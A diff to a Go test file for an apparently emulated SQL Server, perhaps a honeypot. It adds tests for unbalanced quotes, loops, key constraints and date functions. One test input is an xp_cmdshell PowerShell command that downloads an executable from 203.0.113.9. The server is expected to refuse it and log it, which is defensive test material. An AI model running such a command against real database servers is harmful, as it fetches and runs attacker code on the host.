@@ -10,6 +10,7 @@ import (
 	"io"
 	"net"
 	"net/netip"
+	"regexp"
 	"slices"
 	"strings"
 	"testing"
@@ -582,6 +583,63 @@ func TestToolsAndTables(t *testing.T) {
 	}
 	if !asked {
 		t.Error("the password for another server is not recorded")
+	}
+}
+
+// A quote that nobody doubled ends the command early. The server runs nothing of the batch, and says why.
+func TestBrokenQuotes(t *testing.T) {
+	c := dial(t)
+	c.enter()
+	for sql, want := range map[string]string{
+		"exec master..xp_cmdshell 'echo a'b c'": "[] [] [102: Incorrect syntax near 'b'. 105: Unclosed quotation mark after the character string ''.] []",
+		"print 1 exec xp_cmdshell 'powershell (New-Object Net.WebClient).DownloadFile('http://203.0.113.9/a.exe','c:\\a.exe')'": "[] [] [102: Incorrect syntax near 'http'.] []",
+		"select 'abc":                         "[] [] [105: Unclosed quotation mark after the character string 'abc'. 102: Incorrect syntax near 'abc'.] []",
+		"xp_cmdshell 'echo a' 'b'":            "[] [] [102: Incorrect syntax near 'b'.] []",
+		"exec xp_cmdshell 'echo '+'a'":        "[] [] [102: Incorrect syntax near '+'.] []",
+		"exec xp_cmdshell 'echo it''s';":      "[output] [[it's] [NULL]] [] []",
+		"exec xp_cmdshell 'echo a' print 'b'": "[output] [[a] [NULL]] [] [0: b]",
+		"declare @c varchar(99)='echo a' exec @r=xp_cmdshell @c,no_output select 1 a": "[a] [[1]] [] []",
+	} {
+		if a := c.batch(sql).String(); a != want {
+			t.Errorf("%s\n got %s\nwant %s", sql, a, want)
+		}
+	}
+	for _, e := range c.events() {
+		if strings.HasPrefix(e.Command, "print 1 exec") && strings.Contains(e.Command, "http://203.0.113.9/a.exe") {
+			return
+		}
+	}
+	t.Error("what was refused is not on record")
+}
+
+func TestLoopsKeysAndDates(t *testing.T) {
+	c := dial(t)
+	c.enter()
+	for _, q := range [][2]string{
+		{"declare @i int=0 while @i<3 begin set @i=@i+1 if @i=2 continue print @i end print 'end'", "[] [] [] [0: 1 0: 3 0: end]"},
+		{"declare @i int=0 while 1=1 begin set @i=@i+1 if @i=4 break end select @i n", "[n] [[4]] [] []"},
+		{"declare @i int=0 while @i<3 set @i=@i+1 select @i n", "[n] [[3]] [] []"},
+		{"while 1=0 begin print 'no' end print 'yes'", "[] [] [] [0: yes]"},
+		{"create table u (a int unique, b nvarchar(9), primary key (b)); insert u values (1,'x'),(2,'y')", "[] [] [] []"},
+		{"insert u values (3,'z'),(1,'w')", "[] [] [2627: Violation of UNIQUE KEY constraint 'UQ__u__#'. Cannot insert duplicate key in object 'dbo.u'. The duplicate key value is (1).] [3621: The statement has been terminated.]"},
+		{"insert u values (4,'X')", "[] [] [2627: Violation of PRIMARY KEY constraint 'PK__u__#'. Cannot insert duplicate key in object 'dbo.u'. The duplicate key value is (X).] [3621: The statement has been terminated.]"},
+		{"update u set a=1", "[] [] [2627: Violation of UNIQUE KEY constraint 'UQ__u__#'. Cannot insert duplicate key in object 'dbo.u'. The duplicate key value is (1).] [3621: The statement has been terminated.]"},
+		{"select a,b from u", "[a b] [[1 x] [2 y]] [] []"},
+		{"begin try insert u values (1,'q') end try begin catch select error_number() e end catch", "[e] [[2627]] [] []"},
+		{"create table w (a int, b int); create unique nonclustered index ix on w (a desc); insert w values (1,1); insert w values (1,2)", "[] [] [2601: Cannot insert duplicate key row in object 'dbo.w' with unique index 'ix'. The duplicate key value is (1).] [3621: The statement has been terminated.]"},
+		{"select name,type from sys.objects where name='u'", "[name type] [[u U ]] [] []"},
+		{"select table_name,column_name,data_type from information_schema.columns where table_name='u'", "[TABLE_NAME COLUMN_NAME DATA_TYPE] [[u a int] [u b nvarchar]] [] []"},
+		{"select datepart(year,'2026-03-04 05:06:07') y, datepart(dw,'2026-03-04') w, datename(month,'2026-03-04') m, datediff(day,'2026-03-04','2026-04-01') d, datediff(week,'2026-03-07','2026-03-08') k", "[y w m d k] [[2026 4 March 28 1]] [] []"},
+		{"select datename(day,dateadd(month,1,'2026-01-31')) a, year('2026-01-31') b", "[a b] [[28 2026]] [] []"},
+	} {
+		got := regexp.MustCompile(`__[0-9A-F]{16}`).ReplaceAllString(c.batch(q[0]).String(), "__#")
+		if got != q[1] {
+			t.Errorf("%s\n got %s\nwant %s", q[0], got, q[1])
+		}
+	}
+	now := time.Now().UTC().Year()
+	if a := c.batch("select datepart(year, getdate())").String(); !strings.Contains(a, fmt.Sprint("[[", now)) {
+		t.Errorf("the year: %s", a)
 	}
 }
 
